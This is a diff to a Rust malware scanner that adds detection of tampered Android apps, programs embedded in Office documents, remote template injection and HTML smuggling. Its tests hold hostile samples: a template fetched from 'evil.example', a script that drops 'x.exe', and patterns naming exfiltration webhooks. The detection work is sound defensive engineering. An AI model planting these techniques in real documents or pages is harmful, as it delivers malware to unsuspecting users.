@@ -9,6 +9,7 @@ use flate2::read::ZlibDecoder;
 use regex::Regex;
 use regex::bytes::Regex as BytesRegex;
 use url::Url;
+use zip::CompressionMethod;
 
 use super::Signal;
 use super::file::{self, FileKind};
@@ -40,6 +41,8 @@ pub enum Power {
     DrawsOverApps,
     DeviceAdmin,
     InstallsApps,
+    ReadsNotifications,
+    ReadsCards,
 }
 
 const POWERS: &[(Power, &[&str])] = &[
@@ -72,6 +75,17 @@ const POWERS: &[(Power, &[&str])] = &[
         Power::InstallsApps,
         &["android.permission.REQUEST_INSTALL_PACKAGES"],
     ),
+    (
+        Power::ReadsNotifications,
+        &["android.permission.BIND_NOTIFICATION_LISTENER_SERVICE"],
+    ),
+    (
+        Power::ReadsCards,
+        &[
+            "android.permission.NFC",
+            "android.permission.BIND_NFC_SERVICE",
+        ],
+    ),
 ];
 
 #[derive(Debug, Default)]
@@ -86,8 +100,15 @@ pub fn look(kind: FileKind, bytes: &[u8]) -> Inside {
     match kind {
         FileKind::AndroidApp => app(bytes),
         FileKind::Archive => archive(bytes),
-        FileKind::Document if has_macros(bytes) => Inside {
-            signals: vec![Signal::MacroDocument],
+        FileKind::Document => Inside {
+            signals: [
+                (has_macros(bytes), Signal::MacroDocument),
+                (loads_on_open(bytes), Signal::LoadsOnOpen),
+                (holds_program(bytes), Signal::ProgramInArchive),
+            ]
+            .into_iter()
+            .filter_map(|(found, signal)| found.then_some(signal))
+            .collect(),
             ..Inside::default()
         },
         FileKind::Pdf => pdf(bytes),
@@ -96,9 +117,24 @@ pub fn look(kind: FileKind, bytes: &[u8]) -> Inside {
     }
 }
 
+/// An .xapk or .apks is a zip around the app itself.
 fn app(bytes: &[u8]) -> Inside {
+    if file::open_zip(bytes).is_some_and(|zip| zip.index_for_name("AndroidManifest.xml").is_none())
+    {
+        return nested_app(bytes).unwrap_or_default();
+    }
+    single_app(bytes)
+}
+
+fn single_app(bytes: &[u8]) -> Inside {
     let Some(manifest) = zip_entry(bytes, "AndroidManifest.xml", MAX_ENTRY_BYTES) else {
-        return Inside::default();
+        return Inside {
+            signals: dodges_scanners(bytes)
+                .then_some(Signal::TamperedApp)
+                .into_iter()
+                .collect(),
+            ..Inside::default()
+        };
     };
     let strings = chunks(&manifest)
         .into_iter()
@@ -127,6 +163,23 @@ fn app(bytes: &[u8]) -> Inside {
         powers,
         links: Vec::new(),
     }
+}
+
+/// Android opens a manifest marked as locked or packed in an unknown way; most scanners don't.
+fn dodges_scanners(bytes: &[u8]) -> bool {
+    let Some(mut archive) = file::open_zip(bytes) else {
+        return false;
+    };
+    (0..archive.len()).any(|index| {
+        archive.by_index_raw(index).is_ok_and(|entry| {
+            entry.name().is_ok_and(|name| name == "AndroidManifest.xml")
+                && (entry.encrypted()
+                    || !matches!(
+                        entry.compression(),
+                        CompressionMethod::Stored | CompressionMethod::Deflated
+                    ))
+        })
+    })
 }
 
 /// Zipped web pages are only flagged by what they do, since site and blog exports are full of them.
@@ -162,10 +215,11 @@ fn nested_app(bytes: &[u8]) -> Option<Inside> {
     let name = archive
         .file_names()
         .filter_map(Result::ok)
+        .filter(|name| !name.starts_with("config.") && !name.starts_with("split_"))
         .find(|name| file::kind_from_name(name) == Some(FileKind::AndroidApp))?
         .into_owned();
     let inner = zip_entry(bytes, &name, MAX_NESTED_APP_BYTES)?;
-    Some(app(&inner))
+    Some(single_app(&inner))
 }
 
 /// An entry declared bigger than `cap` is skipped rather than read, so a padded manifest goes unread;
@@ -314,7 +368,79 @@ fn has_macros(bytes: &[u8]) -> bool {
         archive
             .file_names()
             .filter_map(Result::ok)
-            .any(|name| name.to_ascii_lowercase().ends_with("vbaproject.bin"))
+            .map(|name| name.to_ascii_lowercase())
+            .any(|name| name.ends_with("vbaproject.bin") || name.contains("/macrosheets/"))
+    })
+}
+
+const MAX_OBJECTS: usize = 20;
+const MAX_OBJECT_BYTES: u64 = 256 * 1024;
+/// A file dropped into a document keeps its name, then its old path.
+static PACKED_OBJECT: LazyLock<BytesRegex> = LazyLock::new(|| {
+    BytesRegex::new(r"(?s-u)\x02\x00([^\x00]{1,255})\x00[^\x00]{1,255}\x00").expect("valid regex")
+});
+
+fn holds_program(bytes: &[u8]) -> bool {
+    let names_program = |object: &[u8]| {
+        PACKED_OBJECT.captures_iter(object).any(|captures| {
+            file::kind_from_name(&String::from_utf8_lossy(&captures[1]))
+                .is_some_and(file::is_program)
+        })
+    };
+    if bytes.starts_with(OLE) {
+        return names_program(bytes);
+    }
+    let Some(mut archive) = file::open_zip(bytes) else {
+        return false;
+    };
+    let objects: Vec<String> = archive
+        .file_names()
+        .filter_map(Result::ok)
+        .filter(|name| name.contains("/embeddings/"))
+        .take(MAX_OBJECTS)
+        .map(|name| name.into_owned())
+        .collect();
+    objects.iter().any(|name| {
+        let mut head = Vec::new();
+        archive.by_name(name).is_ok_and(|object| {
+            let _ = object.take(MAX_OBJECT_BYTES).read_to_end(&mut head);
+            names_program(&head)
+        })
+    })
+}
+
+const MAX_RELATION_FILES: usize = 20;
+static REMOTE_PART: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#"(?is)<Relationship\s[^>]*/(?:attachedTemplate|oleObject|frame)["'][^>]*>"#)
+        .expect("valid regex")
+});
+static REMOTE_TARGET: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#"(?i)Target\s*=\s*["'](?:mhtml:)?https?://"#).expect("valid regex")
+});
+
+/// A template or object fetched from the web, or an RTF object that runs without a click.
+fn loads_on_open(bytes: &[u8]) -> bool {
+    if bytes.starts_with(file::RTF) {
+        let object = br"\objupdate";
+        return bytes.windows(object.len()).any(|window| window == object);
+    }
+    let relations: Vec<String> = file::open_zip(bytes)
+        .map(|archive| {
+            archive
+                .file_names()
+                .filter_map(Result::ok)
+                .filter(|name| name.ends_with(".rels"))
+                .take(MAX_RELATION_FILES)
+                .map(|name| name.into_owned())
+                .collect()
+        })
+        .unwrap_or_default();
+    relations.iter().any(|name| {
+        zip_entry(bytes, name, MAX_ENTRY_BYTES).is_some_and(|xml| {
+            REMOTE_PART
+                .find_iter(&String::from_utf8_lossy(&xml))
+                .any(|part| REMOTE_TARGET.is_match(part.as_str()))
+        })
     })
 }
 
@@ -404,6 +530,15 @@ static EXFILTRATION: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(r"(?i)api\.telegram\.org/bot|discord(?:app)?\.com/api/webhooks|hooks\.slack\.com/")
         .expect("valid regex")
 });
+/// A program or archive written into the page as base64.
+static HIDDEN_FILE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#"["'`,](?:TVqQ|TVpQ|TVoA|UEsDB|N3q8rycc|UmFyIRo)[A-Za-z0-9+/]{16}"#)
+        .expect("valid regex")
+});
+static SAVES_FILE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r"(?i)createObjectURL|msSaveOrOpenBlob|msSaveBlob|data:application/")
+        .expect("valid regex")
+});
 static FORM_ACTION: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(r#"(?is)<form[^>]+action\s*=\s*["']?(https?://[^"'\s>]+)"#).expect("valid regex")
 });
@@ -427,6 +562,9 @@ fn web_page(bytes: &[u8]) -> Inside {
         });
     if EXFILTRATION.is_match(&html) || posts_password {
         signals.push(Signal::SendsToAttacker);
+    }
+    if HIDDEN_FILE.is_match(&html) && SAVES_FILE.is_match(&html) {
+        signals.push(Signal::DropsFile);
     }
     let links = PAGE_LINK.captures_iter(&html).filter_map(|captures| {
         captures
@@ -544,6 +682,45 @@ pub(crate) mod tests {
     }
 
     #[test]
+    fn app_bundles_show_what_the_app_inside_can_do() {
+        let app = zipped(&[(
+            "AndroidManifest.xml",
+            &manifest("org.example.app", &["android.permission.READ_SMS"]),
+        )]);
+        let bundle = zipped(&[("config.arm64.apk", b"PK"), ("base.apk", &app)]);
+        assert_eq!(
+            look(FileKind::AndroidApp, &bundle).powers,
+            [Power::ReadsSms]
+        );
+        let deep = zipped(&[("base.apk", &zipped(&[("base.apk", &app)]))]);
+        assert!(look(FileKind::AndroidApp, &deep).powers.is_empty());
+    }
+
+    #[test]
+    fn programs_and_old_macros_inside_documents_are_flagged() {
+        let types = ("[Content_Types].xml", b"<Types/>".as_slice());
+        let mut object = OLE.to_vec();
+        object.extend(b"\x02\0invoice.exe\0C:\\a\\invoice.exe\0MZ");
+        let with = |name: &str, bytes: &[u8]| {
+            look(FileKind::Document, &zipped(&[types, (name, bytes)])).signals
+        };
+        assert_eq!(
+            with("word/embeddings/oleObject1.bin", &object),
+            [Signal::ProgramInArchive]
+        );
+        assert!(with("word/embeddings/oleObject1.bin", b"\0chart.xlsx\0").is_empty());
+        assert_eq!(
+            with("xl/macrosheets/sheet1.xml", b"<m/>"),
+            [Signal::MacroDocument]
+        );
+        let rels = b"<Relationship Type='http://x/attachedTemplate' Target='https://evil.example/a.dotm'/>";
+        assert_eq!(
+            with("word/_rels/settings.xml.rels", rels),
+            [Signal::LoadsOnOpen]
+        );
+    }
+
+    #[test]
     fn apps_show_what_they_can_do() {
         let trojan = zipped(&[(
             "AndroidManifest.xml",
@@ -579,6 +756,93 @@ pub(crate) mod tests {
                 .signals
                 .is_empty()
         );
+    }
+
+    #[test]
+    fn apps_that_read_notifications_or_cards_are_noted() {
+        let powers = |permission: &str| {
+            let app = zipped(&[(
+                "AndroidManifest.xml",
+                &manifest("org.example.app", &[permission]),
+            )]);
+            look(FileKind::AndroidApp, &app).powers
+        };
+        assert_eq!(
+            powers("android.permission.BIND_NOTIFICATION_LISTENER_SERVICE"),
+            [Power::ReadsNotifications]
+        );
+        assert_eq!(powers("android.permission.NFC"), [Power::ReadsCards]);
+    }
+
+    #[test]
+    fn apps_packed_to_dodge_scanners_are_flagged() {
+        let app = zipped(&[("AndroidManifest.xml", &manifest("org.example.app", &[]))]);
+        assert!(look(FileKind::AndroidApp, &app).signals.is_empty());
+        let mut odd = app.clone();
+        let central = odd.windows(4).position(|w| w == b"PK\x01\x02").unwrap();
+        for at in [8, central + 10] {
+            odd[at..at + 2].copy_from_slice(&0x1234u16.to_le_bytes());
+        }
+        assert_eq!(
+            look(FileKind::AndroidApp, &odd).signals,
+            [Signal::TamperedApp]
+        );
+    }
+
+    #[test]
+    fn documents_that_load_something_when_opened_are_flagged() {
+        let docx = |rels: &str| {
+            zipped(&[
+                ("[Content_Types].xml", b"<Types/>".as_slice()),
+                ("word/_rels/settings.xml.rels", rels.as_bytes()),
+            ])
+        };
+        let relation = |kind: &str, target: &str| {
+            format!(
+                r#"<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/{kind}" Target="{target}" TargetMode="External"/></Relationships>"#
+            )
+        };
+        for kind in ["attachedTemplate", "oleObject"] {
+            let bytes = docx(&relation(kind, "https://evil.example/a.dotm"));
+            assert_eq!(
+                look(FileKind::Document, &bytes).signals,
+                [Signal::LoadsOnOpen],
+                "{kind}"
+            );
+        }
+        for (kind, target) in [
+            ("hyperlink", "https://example.com/"),
+            ("attachedTemplate", "file:///C:/Templates/Normal.dotm"),
+        ] {
+            let bytes = docx(&relation(kind, target));
+            assert!(
+                look(FileKind::Document, &bytes).signals.is_empty(),
+                "{kind}"
+            );
+        }
+        assert_eq!(
+            look(
+                FileKind::Document,
+                br"{\rtf1{\object\objemb\objupdate{\*\objdata 01}}}"
+            )
+            .signals,
+            [Signal::LoadsOnOpen]
+        );
+        assert!(
+            look(FileKind::Document, br"{\rtf1 hello}")
+                .signals
+                .is_empty()
+        );
+    }
+
+    #[test]
+    fn pages_with_a_file_hidden_inside_are_flagged() {
+        let page = br#"<script>const d=atob("TVqQAAMAAAAEAAAA//8AALgAAAAAAAAA");
+            const b=new Blob([d]);a.href=URL.createObjectURL(b);a.download="x.exe";a.click()</script>"#;
+        assert_eq!(look(FileKind::WebPage, page).signals, [Signal::DropsFile]);
+        let export = br#"<script>const b=new Blob([csv]);a.href=URL.createObjectURL(b)</script>
+            <img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAUA">"#;
+        assert!(look(FileKind::WebPage, export).signals.is_empty());
     }
 
     #[test]
